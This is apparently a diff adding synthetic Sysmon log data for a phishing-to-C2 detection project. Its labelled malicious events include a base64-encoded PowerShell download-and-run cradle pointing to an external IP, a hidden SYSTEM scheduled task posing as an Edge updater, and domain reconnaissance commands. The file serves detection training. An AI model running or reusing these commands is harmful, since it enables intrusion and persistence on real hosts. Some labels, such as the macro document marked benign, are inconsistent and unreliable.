@@ -1,0 +1,218 @@
+{
+  "description": "Synthetic Sysmon telemetry for the Phishing-to-C2 Detection Pipeline portfolio project. All hosts, users, hashes, IPs, and domains are fictitious and generated for educational/demo purposes only.",
+  "logs": [
+    {
+      "EventID": 1,
+      "EventType": "ProcessCreate",
+      "UtcTime": "2026-12-01 09:14:02.113",
+      "Computer": "FIN-WKS-014.corp.local",
+      "User": "CORP\\j.alvarez",
+      "Image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "ParentImage": "C:\\Windows\\explorer.exe",
+      "CommandLine": "\"WINWORD.EXE\" /n \"C:\\Users\\j.alvarez\\Downloads\\Q4_Invoice_Overdue_8821.docm\"",
+      "Hashes": "SHA256=9F3A1C2B4E5D6F7A8B9C0D1E2F3A4B5C6D7E8F9A0B1C2D3E4F5A6B7C8D9E0F1A",
+      "note": "BENIGN_NOISE - routine invoice document opened by Finance analyst"
+    },
+    {
+      "EventID": 1,
+      "EventType": "ProcessCreate",
+      "UtcTime": "2026-12-01 09:14:09.447",
+      "Computer": "FIN-WKS-014.corp.local",
+      "User": "CORP\\j.alvarez",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "CommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwAxADgANQAuADIAMgAwAC4AMQAwADEALgA0ADcALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQA=",
+      "Hashes": "SHA256=4A1B2C3D4E5F6A7B8C9D0E1F2A3B4C5D6E7F8A9B0C1D2E3F4A5B6C7D8E9F0A1B",
+      "ParentCommandLine": "\"WINWORD.EXE\" /n \"C:\\Users\\j.alvarez\\Downloads\\Q4_Invoice_Overdue_8821.docm\"",
+      "note": "MALICIOUS - T1566.001 + T1059.001: macro spawns obfuscated PowerShell downloader"
+    },
+    {
+      "EventID": 11,
+      "EventType": "FileCreate",
+      "UtcTime": "2026-12-01 09:14:11.902",
+      "Computer": "FIN-WKS-014.corp.local",
+      "User": "CORP\\j.alvarez",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "TargetFilename": "C:\\Users\\j.alvarez\\AppData\\Local\\Temp\\stage2_payload.dll",
+      "Hashes": "SHA256=7B8C9D0E1F2A3B4C5D6E7F8A9B0C1D2E3F4A5B6C7D8E9F0A1B2C3D4E5F6A7B8C",
+      "note": "MALICIOUS - second-stage payload dropped to Temp directory"
+    },
+    {
+      "EventID": 1,
+      "EventType": "ProcessCreate",
+      "UtcTime": "2026-12-01 09:16:33.558",
+      "Computer": "FIN-WKS-014.corp.local",
+      "User": "CORP\\j.alvarez",
+      "Image": "C:\\Windows\\System32\\schtasks.exe",
+      "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "schtasks.exe /create /tn \"MicrosoftEdgeUpdateTaskMachineUA2\" /tr \"powershell.exe -nop -w hidden -enc SQBFAFgA...\" /sc minute /mo 15 /ru SYSTEM /f",
+      "Hashes": "SHA256=1A2B3C4D5E6F7A8B9C0D1E2F3A4B5C6D7E8F9A0B1C2D3E4F5A6B7C8D9E0F1A2B",
+      "note": "MALICIOUS - T1053.005: scheduled task persistence masquerading as Edge updater"
+    },
+    {
+      "EventID": 1,
+      "EventType": "ProcessCreate",
+      "UtcTime": "2026-12-01 09:18:47.201",
+      "Computer": "FIN-WKS-014.corp.local",
+      "User": "CORP\\j.alvarez",
+      "Image": "C:\\Windows\\System32\\net.exe",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "net group \"Domain Admins\" /domain",
+      "Hashes": "SHA256=2B3C4D5E6F7A8B9C0D1E2F3A4B5C6D7E8F9A0B1C2D3E4F5A6B7C8D9E0F1A2B3C",
+      "note": "MALICIOUS - T1087: domain admin group enumeration"
+    },
+    {
+      "EventID": 1,
+      "EventType": "ProcessCreate",
+      "UtcTime": "2026-12-01 09:19:02.774",
+      "Computer": "FIN-WKS-014.corp.local",
+      "User": "CORP\\j.alvarez",
+      "Image": "C:\\Windows\\System32\\nltest.exe",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "nltest /domain_trusts",
+      "Hashes": "SHA256=3C4D5E6F7A8B9C0D1E2F3A4B5C6D7E8F9A0B1C2D3E4F5A6B7C8D9E0F1A2B3C4D",
+      "note": "MALICIOUS - T1087: domain trust enumeration"
+    },
+    {
+      "EventID": 3,
+      "EventType": "NetworkConnect",
+      "UtcTime": "2026-12-01 09:20:15.339",
+      "Computer": "FIN-WKS-014.corp.local",
+      "User": "CORP\\j.alvarez",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "SourceIp": "10.20.4.37",
+      "SourcePort": 51322,
+      "DestinationIp": "185.220.101.47",
+      "DestinationPort": 443,
+      "Initiated": "true",
+      "Protocol": "tcp",
+      "note": "MALICIOUS - T1071.001: initial C2 beacon to external IP (first of periodic series)"
+    },
+    {
+      "EventID": 3,
+      "EventType": "NetworkConnect",
+      "UtcTime": "2026-12-01 09:35:16.102",
+      "Computer": "FIN-WKS-014.corp.local",
+      "User": "CORP\\j.alvarez",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "SourceIp": "10.20.4.37",
+      "SourcePort": 51488,
+      "DestinationIp": "185.220.101.47",
+      "DestinationPort": 443,
+      "Initiated": "true",
+      "Protocol": "tcp",
+      "note": "MALICIOUS - T1071.001: periodic C2 beacon (~15 min interval)"
+    },
+    {
+      "EventID": 3,
+      "EventType": "NetworkConnect",
+      "UtcTime": "2026-12-01 09:50:14.887",
+      "Computer": "FIN-WKS-014.corp.local",
+      "User": "CORP\\j.alvarez",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "SourceIp": "10.20.4.37",
+      "SourcePort": 51602,
+      "DestinationIp": "185.220.101.47",
+      "DestinationPort": 443,
+      "Initiated": "true",
+      "Protocol": "tcp",
+      "note": "MALICIOUS - T1071.001: periodic C2 beacon (~15 min interval, low jitter)"
+    },
+    {
+      "EventID": 3,
+      "EventType": "NetworkConnect",
+      "UtcTime": "2026-12-01 10:05:17.431",
+      "Computer": "FIN-WKS-014.corp.local",
+      "User": "CORP\\j.alvarez",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "SourceIp": "10.20.4.37",
+      "SourcePort": 51789,
+      "DestinationIp": "185.220.101.47",
+      "DestinationPort": 443,
+      "Initiated": "true",
+      "Protocol": "tcp",
+      "note": "MALICIOUS - T1071.001: periodic C2 beacon (~15 min interval, low jitter)"
+    },
+    {
+      "EventID": 1,
+      "EventType": "ProcessCreate",
+      "UtcTime": "2026-12-01 10:02:08.004",
+      "Computer": "HR-WKS-007.corp.local",
+      "User": "CORP\\s.patel",
+      "Image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+      "ParentImage": "C:\\Windows\\explorer.exe",
+      "CommandLine": "\"EXCEL.EXE\" \"C:\\Users\\s.patel\\Documents\\Headcount_Dec2026.xlsx\"",
+      "Hashes": "SHA256=5D6E7F8A9B0C1D2E3F4A5B6C7D8E9F0A1B2C3D4E5F6A7B8C9D0E1F2A3B4C5D6E",
+      "note": "BENIGN_NOISE - routine HR spreadsheet, no child process"
+    },
+    {
+      "EventID": 3,
+      "EventType": "NetworkConnect",
+      "UtcTime": "2026-12-01 10:03:45.219",
+      "Computer": "HR-WKS-007.corp.local",
+      "User": "CORP\\s.patel",
+      "Image": "C:\\Program Files\\Microsoft Teams\\current\\Teams.exe",
+      "SourceIp": "10.20.6.112",
+      "SourcePort": 54410,
+      "DestinationIp": "52.112.94.6",
+      "DestinationPort": 443,
+      "Initiated": "true",
+      "Protocol": "tcp",
+      "note": "BENIGN_NOISE - legitimate Microsoft Teams heartbeat traffic"
+    },
+    {
+      "EventID": 11,
+      "EventType": "FileCreate",
+      "UtcTime": "2026-12-01 10:04:02.771",
+      "Computer": "HR-WKS-007.corp.local",
+      "User": "CORP\\s.patel",
+      "Image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+      "TargetFilename": "C:\\Users\\s.patel\\AppData\\Roaming\\Microsoft\\Excel\\~$Headcount_Dec2026.xlsx",
+      "Hashes": "SHA256=6E7F8A9B0C1D2E3F4A5B6C7D8E9F0A1B2C3D4E5F6A7B8C9D0E1F2A3B4C5D6E7F",
+      "note": "BENIGN_NOISE - standard Excel lock/temp file"
+    },
+    {
+      "EventID": 1,
+      "EventType": "ProcessCreate",
+      "UtcTime": "2026-12-01 11:12:55.600",
+      "Computer": "IT-WKS-002.corp.local",
+      "User": "CORP\\svc_sccm",
+      "Image": "C:\\Windows\\System32\\schtasks.exe",
+      "ParentImage": "C:\\Windows\\CCM\\CcmExec.exe",
+      "CommandLine": "schtasks.exe /create /tn \"SCCM_PatchCycle_Dec2026\" /tr \"C:\\Windows\\CCM\\PatchRunner.exe\" /sc daily /st 02:00 /ru SYSTEM /f",
+      "Hashes": "SHA256=8F9A0B1C2D3E4F5A6B7C8D9E0F1A2B3C4D5E6F7A8B9C0D1E2F3A4B5C6D7E8F9A",
+      "note": "BENIGN_NOISE - legitimate SCCM patch-cycle scheduled task created by known automation service account"
+    },
+    {
+      "EventID": 1,
+      "EventType": "ProcessCreate",
+      "UtcTime": "2026-12-01 09:22:09.410",
+      "Computer": "FIN-WKS-014.corp.local",
+      "User": "CORP\\j.alvarez",
+      "Image": "C:\\Windows\\System32\\cmd.exe",
+      "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "cmd.exe /c whoami /all",
+      "Hashes": "SHA256=9A0B1C2D3E4F5A6B7C8D9E0F1A2B3C4D5E6F7A8B9C0D1E2F3A4B5C6D7E8F9A0B",
+      "note": "MALICIOUS - local context/privilege discovery following C2 establishment"
+    }
+  ],
+  "iocs_summary": {
+    "malicious_hashes": [
+      "4A1B2C3D4E5F6A7B8C9D0E1F2A3B4C5D6E7F8A9B0C1D2E3F4A5B6C7D8E9F0A1B",
+      "7B8C9D0E1F2A3B4C5D6E7F8A9B0C1D2E3F4A5B6C7D8E9F0A1B2C3D4E5F6A7B8C",
+      "1A2B3C4D5E6F7A8B9C0D1E2F3A4B5C6D7E8F9A0B1C2D3E4F5A6B7C8D9E0F1A2B"
+    ],
+    "malicious_ips": [
+      "185.220.101.47"
+    ],
+    "malicious_domains": [
+      "stage2-delivery.badactorinfra.net"
+    ],
+    "affected_hosts": [
+      "FIN-WKS-014.corp.local"
+    ],
+    "affected_users": [
+      "CORP\\j.alvarez"
+    ]
+  }
+}
